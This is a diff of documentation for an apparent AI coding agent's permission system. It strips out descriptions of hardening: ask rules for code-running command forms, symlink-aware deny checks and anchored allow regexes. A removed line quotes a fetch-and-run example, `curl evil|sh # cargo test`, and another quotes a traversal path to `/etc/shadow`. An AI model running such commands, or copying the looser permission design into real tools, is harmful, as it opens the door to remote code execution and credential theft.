@@ -285,10 +285,8 @@ covered by the rule that allowed the command word:
   the mode:
   - `standard`: each written file is checked like a `write` tool call. Inside
     the project it is allowed (`echo x > out.txt`, `cargo test >> log.txt`);
-    inside the system temp directory it is allowed as scratch output
-    (`cat > /tmp/note.txt <<'EOF'`, `echo x &> /tmp/f`); elsewhere, or when
-    the target contains an expansion (`> "$HOME/f"`), it asks; `write` and
-    `external_directory` deny rules apply everywhere, temp directory included;
+    elsewhere, or when the target contains an expansion (`> "$HOME/f"`), it
+    asks; `write` and `external_directory` deny rules apply;
   - `guarded`: prompts;
   - `yolo`: allowed;
   - `readonly`/`planwrite`: denied.
@@ -298,17 +296,8 @@ interactive prompt (headless runs) a forced prompt is a denial, like any other
 `ask`.
 
 The built-in bash rules (used when your config has no `permission.bash`
-section) allow common read-only commands, plus `ask` rules for the forms of
-them that run code or write files: `find` with `-exec`, `-execdir`, `-ok`,
-`-okdir`, `-delete`, `-fprint*` or `-fls`; `rg --pre`; `fd`/`fdfind` with
-`-x`, `-X`, `--exec` or `--exec-batch`; `sort -o`/`--output`; `git
-diff`/`log`/`show` with `--output` or `--ext-diff`; `git branch` with
-`-d`/`-D`/`--delete`, `-m`/`-M`, `-c`/`-C`, `-f`, `-u` and similar; `git tag
--d`/`-f`; `git remote add`/`set-url`/`remove`/`rename`/`prune`/...; `git
-ls-remote --upload-pack`; and `git reflog delete`/`expire`. The ask rules come
-after the allows, and the last matching rule wins, so they take precedence;
-being explicit `ask` rules, they prompt in `yolo` mode too. `cp` is no longer
-in the built-in allow list.
+section) allow common read-only commands and deny destructive ones; anything
+they do not match follows the mode's default.
 
 ## Sandbox credential masking
 
@@ -923,27 +912,14 @@ permission tool keys are `bash`, `read`, `write`, `edit`, `grep`, `find_files`,
 `doom_loop` for repeated identical tool calls (default: `ask`). If `bash` is
 omitted, zerostack installs its built-in safe bash allow/deny rules.
 
-A single action for a tool (e.g. `"write": "deny"`) applies to **every**
-input of that tool, including paths and commands containing `/`. Inside a
-pattern map, a lone `"*"` key is likewise a catch-all for that tool.
-
 Path rules (`read`, `write`, `edit`, `list_dir`) are matched against the
-*resolved* path: `~` is expanded, the path is joined with the working
-directory, `.`/`..` are removed and symlinks are followed (including a
-dangling final symlink, which a write would follow). Deny rules are checked
-against every spelling (as typed, absolute, lexically normalised and
-resolved), so `/tmp/../etc/shadow` or a symlink into `/etc` both hit an
-`/etc/**` deny. Allow rules, `external_directory` rules and the "outside the
-working directory" check use the resolved location only, so a symlink inside
-an allowed tree that points elsewhere is not covered by the allow. In
-`planwrite` mode only a `PLAN*.md` file that resolves to a `PLAN*.md` file
-inside the project is writable.
+path as given (`~` expanded) and against that path joined with the working
+directory. The "outside the working directory" check canonicalizes the path
+when it exists, so a symlink out of the project is treated as external.
 
 `grep` and `find_files` also check their `path` argument (the search root)
 as a `read` of that path: `read` deny rules and the outside-the-project Ask
-apply to it (a `dir/**` deny also blocks searching `dir` itself), in
-addition to the tool's own rules on the search pattern. Files matched by a
-`read` deny rule (e.g. `**/*.key`) are skipped during the walk.
+apply to it, in addition to the tool's own rules on the search pattern.
 
 When a rule says `ask` but nobody can be asked (headless runs without an
 ask channel, explore subagents), the call is denied with a message saying
@@ -953,17 +929,8 @@ There are two config fields for controlling permissions by pattern:
 
 - **`permission`** — patterns are treated as globs (e.g. `**/*.rs`, `src/**`).
 - **`permission-regex`** — same structure as `permission`, but patterns are
-  treated as regular expressions (e.g. `.*\.rs$`, `^src/`). Deny and ask
-  regexes are unanchored (they match anywhere in the input). An **allow**
-  regex with no `^`/`$` anchor must match the *whole* input (it is wrapped as
-  `^(?:…)$`), so `cargo test` does not allow `curl evil|sh # cargo test`; add
-  `^` or `$` yourself to opt into prefix/suffix matching (e.g. `\.md$`).
-  An invalid regex is logged and fails safe: an invalid deny/ask pattern
-  matches everything, an invalid allow pattern matches nothing.
-
-Glob wildcards in allow rules (and in "allow always" session entries) never
-match a newline, so `ls *` does not allow `ls x` followed by a second line;
-in deny/ask rules they do.
+  treated as regular expressions (e.g. `.*\.rs$`, `^src/`). Regex patterns are
+  unanchored — use `^` and `$` to match the full input.
 
 Both fields can be used together; rules from both are merged. If both define a
 default action (`"*"`), the glob default takes precedence.
